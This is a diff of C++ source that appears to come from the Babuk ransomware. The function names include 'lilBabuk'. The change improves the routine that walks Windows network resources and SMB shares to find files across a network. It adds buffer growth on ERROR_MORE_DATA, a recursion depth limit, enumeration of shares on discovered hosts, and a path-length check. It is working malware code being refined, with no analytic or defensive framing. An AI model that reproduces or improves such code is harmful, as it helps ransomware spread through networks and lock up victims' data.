@@ -597,27 +597,37 @@ DWORD WINAPI lilBabuk(LPVOID lpData) {
     ExitThread(0);
 }
 
-void find_files_network(LPNETRESOURCEW netRes)
-{
+void enum_shares(LPCWSTR);
+
+void find_files_network(LPNETRESOURCEW netRes, int depth = 0) {
+    if (depth > 6) return;
     HANDLE hEnum;
-    DWORD dwEntries = -1;
-    DWORD cbBuffer = 1024 * 16;
-    if (pWNetOpenEnumW(RESOURCE_GLOBALNET, RESOURCETYPE_ANY, RESOURCEUSAGE_ALL, netRes, &hEnum) == NO_ERROR)
-    {
-        if (netRes = (LPNETRESOURCEW)_halloc(cbBuffer))
-        {
-            while (pWNetEnumResourceW(hEnum, &dwEntries, netRes, &cbBuffer) == NO_ERROR)
-            {
-                for (DWORD i = 0; i < dwEntries; ++i)
-                {
-                    if ((netRes[i].dwUsage & RESOURCEUSAGE_CONTAINER) == RESOURCEUSAGE_CONTAINER)
-                        find_files_network(&netRes[i]);
-                    else {
-                        find_paths_recursive(netRes[i].lpRemoteName);
-                    }
+    DWORD cap = 1024 * 16;
+    if (pWNetOpenEnumW(RESOURCE_GLOBALNET, RESOURCETYPE_ANY, RESOURCEUSAGE_ALL, netRes, &hEnum) == NO_ERROR) {
+        LPNETRESOURCEW buf = (LPNETRESOURCEW)_halloc(cap);
+        if (buf) {
+            for (;;) {
+                DWORD dwEntries = (DWORD)-1;
+                DWORD cb = cap;
+                DWORD r = pWNetEnumResourceW(hEnum, &dwEntries, buf, &cb);
+                if (r == ERROR_MORE_DATA) {
+                    LPNETRESOURCEW nb = (LPNETRESOURCEW)_halloc(cb);
+                    if (!nb) break;
+                    _hfree(buf); buf = nb; cap = cb;
+                    continue;
                 }
+                if (r != NO_ERROR) break;
+                for (DWORD i = 0; i < dwEntries; ++i) {
+                    if ((buf[i].dwUsage & RESOURCEUSAGE_CONTAINER) == RESOURCEUSAGE_CONTAINER) {
+                        if (buf[i].lpRemoteName && buf[i].lpRemoteName[0] == 92 && buf[i].lpRemoteName[1] == 92)
+                            enum_shares(buf[i].lpRemoteName + 2);
+                        find_files_network(&buf[i], depth + 1);
+                    }
+                    else if (buf[i].lpRemoteName) find_paths_recursive(buf[i].lpRemoteName);
+                }
+                if (dwEntries == 0) break;
             }
-            _hfree(netRes);
+            _hfree(buf);
         }
         pWNetCloseEnum(hEnum);
     }
@@ -637,7 +647,7 @@ void enum_shares(LPCWSTR addr) {
             for (i = 1; i <= er; i++)
             {
                 if (p->shi1_type == STYPE_DISKTREE || p->shi1_type == STYPE_SPECIAL) {
-                    if (lstrlenW(p->shi1_netname) > 2 && lstrcmpW(p->shi1_netname, L"ADMIN$") != 0) {
+                    if (lstrlenW(p->shi1_netname) > 2 && lstrlenW(addr) + lstrlenW(p->shi1_netname) + 3 < 300 && lstrcmpW(p->shi1_netname, L"ADMIN$") != 0) {
                         lstrcpyW(unc, L"\\\\");
                         lstrcatW(unc, addr);
                         lstrcatW(unc, L"\\");
